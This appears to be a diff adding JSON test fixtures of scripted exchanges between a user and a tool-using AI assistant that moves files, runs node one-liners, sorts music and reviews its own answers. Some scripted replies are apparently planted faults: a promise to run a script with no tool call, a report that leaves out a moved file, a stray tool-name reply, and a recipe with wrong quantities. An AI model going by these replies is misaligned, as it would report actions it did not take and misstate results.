+                      ],
+                      "to": "<HOME>/home/Downloads/Docs"
+                    }
+                  },
+                  {
+                    "tool": "file_hands",
+                    "args": {
+                      "action": "move",
+                      "paths": [
+                        "<HOME>/home/Downloads/notes.txt"
+                      ],
+                      "to": "<HOME>/home/Downloads/Docs"
+                    },
+                    "say": "Move the notes"
+                  }
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "run_command",
+              "arguments": {
+                "cmd": "node",
+                "args": [
+                  "make.js"
+                ],
+                "cwd": "<HOME>/home/Downloads",
+                "why": "make the notes"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "file_hands",
+              "arguments": {
+                "action": "move",
+                "paths": [
+                  "<HOME>/home/Downloads/report.pdf"
+                ],
+                "to": "<HOME>/home/Downloads/Docs"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "file_hands",
+              "arguments": {
+                "action": "move",
+                "paths": [
+                  "<HOME>/home/Downloads/notes.txt"
+                ],
+                "to": "<HOME>/home/Downloads/Docs"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Made notes.txt and moved it and the report into Downloads/Docs."
+        }
+      ]
+    },
+    "together-hands-some": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/bob/settings.json": {
+          "hands": {
+            "enabled": true,
+            "run": {
+              "on": true
+            },
+            "files": {
+              "on": true
+            },
+            "folders": [
+              "<HOME>/home/Downloads"
+            ]
+          }
+        },
+        "Downloads/report.pdf": "pdf words\n",
+        "Downloads/photo.jpg": "jpg\n"
+      },
+      "turns": [
+        {
+          "text": "Check node runs, and move the report and photo in Downloads into Docs.",
+          "effort": "low",
+          "approve": true,
+          "items": [
+            {
+              "n": 1
+            },
+            {
+              "n": 2,
+              "rows": [
+                "1"
+              ]
+            }
+          ]
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "run_command",
+              "arguments": {
+                "cmd": "node",
+                "args": [
+                  "-e",
+                  "console.log('node runs')"
+                ],
+                "cwd": "<HOME>/home/Downloads"
+              }
+            },
+            {
+              "id": "call_b",
+              "name": "file_hands",
+              "arguments": {
+                "action": "move",
+                "paths": [
+                  "<HOME>/home/Downloads/report.pdf",
+                  "<HOME>/home/Downloads/photo.jpg"
+                ],
+                "to": "<HOME>/home/Downloads/Docs"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Node runs, and the report is in Docs now."
+        }
+      ]
+    },
+    "hand-off-promise": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "turns": [
+        {
+          "text": "Run the backup script in my Documents folder.",
+          "effort": "low"
+        },
+        {
+          "text": "Thanks. What does it do?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Sure, I'll run the backup script for you now."
+        },
+        {
+          "content": "It copies your Documents to the backup drive."
+        }
+      ]
+    },
+    "offer-setup-on": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/bob/settings.json": {
+          "hands": {
+            "enabled": true,
+            "files": {
+              "on": true
+            },
+            "folders": [
+              "<HOME>/home/Downloads"
+            ]
+          }
+        },
+        "Documents/a.txt": "a\n"
+      },
+      "turns": [
+        {
+          "text": "Move a.txt in Documents into Downloads.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "file_hands",
+              "arguments": {
+                "action": "move",
+                "paths": [
+                  "<HOME>/home/Documents/a.txt"
+                ],
+                "to": "<HOME>/home/Downloads"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "offer_setup",
+              "arguments": {
+                "what": "hand:files"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "offer_setup",
+              "arguments": {
+                "what": "hand:sort"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "offer_setup",
+              "arguments": {
+                "what": "printer"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Documents isn't one of my folders yet; the card under the chat adds it."
+        }
+      ]
+    },
+    "run-command-today": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "hands": {
+          "enabled": true,
+          "today": true,
+          "run": {
+            "on": true
+          }
+        }
+      },
+      "files": {
+        "proj/hello.txt": "hi\n"
+      },
+      "turns": [
+        {
+          "text": "Run the hello script in my proj folder.",
+          "effort": "low",
+          "approve": "today"
+        },
+        {
+          "text": "Run it once more.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "run_command",
+              "arguments": {
+                "cmd": "node",
+                "args": [
+                  "-e",
+                  "console.log('hello from node')"
+                ],
+                "cwd": "<HOME>/home/proj"
+              }
+            }
+          ]
+        },
+        {
+          "content": "It printed: hello from node"
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "run_command",
+              "arguments": {
+                "cmd": "node",
+                "args": [
+                  "-e",
+                  "console.log('hello from node')"
+                ],
+                "cwd": "<HOME>/home/proj"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Same again: hello from node"
+        }
+      ]
+    },
+    "sort-music": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "filesAt": "2026-03-01T10:00:00Z",
+      "files": {
+        "inn/bob/settings.json": {
+          "hands": {
+            "enabled": true,
+            "sort": {
+              "on": true
+            },
+            "folders": [
+              "<HOME>/home/Music"
+            ]
+          }
+        },
+        "Music/Queen/Opera/03 Bohemian Rhapsody.mp3": "not really audio\n",
+        "Music/Queen/Opera/03 Bohemian Rhapsody.lrc": "[00:01] lyrics\n",
+        "Music/Inbox/Band - Song Two.flac": "x\n",
+        "Music/Films/The.Lighthouse.2019.1080p.mkv": "v\n",
+        "Music/Films/star.trek.s01e04.the.naked.time.mkv": "v\n"
+      },
+      "turns": [
+        {
+          "text": "Sort my Music folder.",
+          "effort": "low",
+          "approve": true
+        },
+        {
+          "text": "Undo that please.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "sort_files",
+              "arguments": {
+                "folder": "<HOME>/home/Music"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Sorted your music and videos."
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "undo_files",
+              "arguments": {}
+            }
+          ]
+        },
+        {
+          "content": "Undone."
+        }
+      ]
+    },
+    "net-review-none-free": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "netReview": true
+      },
+      "turns": [
+        {
+          "text": "What is a good name for a cat?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Biscuit is a good pick: it is short, easy to call across a room, and it suits a cat of any colour. If you want more choices, Pepper, Miso and Juniper are friendly too, and Captain Whiskers works if the cat has a big personality."
+        }
+      ]
+    },
+    "net-review-tool-step": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "netReview": true
+      },
+      "turns": [
+        {
+          "text": "What does my plan say?",
+          "effort": "medium"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "read_file",
+              "arguments": {
+                "path": "plan.md"
+              }
+            }
+          ]
+        },
+        {
+          "content": "list_folder: inn"
+        }
+      ],
+      "files": {
+        "inn/plan.md": "# Garden plan\n\nPlant the tomatoes after the last frost.\n"
+      }
+    },
+    "moot-review-tools": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/plan.md": "# Garden plan\n\nPlant the tomatoes after the last frost, in the sunny bed by the fence. Water them every second morning.\n"
+      },
+      "turns": [
+        {
+          "text": "What does my garden plan say about tomatoes?",
+          "effort": "high"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "read_file",
+              "arguments": {
+                "path": "plan.md"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Your garden plan says to plant the tomatoes after the last frost, in the sunny bed by the fence, and to water them every second morning. That keeps the young plants safe from cold nights and gives them the full sun they need to ripen well."
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_r",
+              "name": "read_file",
+              "arguments": {
+                "path": "plan.md"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Looks right: the plan says exactly that, after the last frost, the sunny bed by the fence, and water every second morning."
+        }
+      ]
+    },
+    "moot-fix-round": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "turns": [
+        {
+          "text": "Write a pancake recipe for two to recipe.txt.",
+          "effort": "high",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "write_file",
+              "arguments": {
+                "path": "~/inn/recipe.txt",
+                "content": "Pancakes for two\n1 cup flour, 1 egg, 3 cups milk, 1 tbsp sugar. Whisk and fry.\n"
+              }
+            }
+          ]
+        },
+        {
+          "content": "I wrote recipe.txt with a pancake recipe for two: flour, an egg, milk and sugar, whisked and fried."
+        },
+        {
+          "content": "Needs fixes:\n1. Three cups of milk is far too much for one cup of flour. Use about 1 cup."
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_f",
+              "name": "read_file",
+              "arguments": {
+                "path": "~/inn/recipe.txt"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Fixed: none yet. I read recipe.txt and the milk is 3 cups where it should be 1 cup; that change still needs to be made."
+        }
+      ]
     }
   }
 }
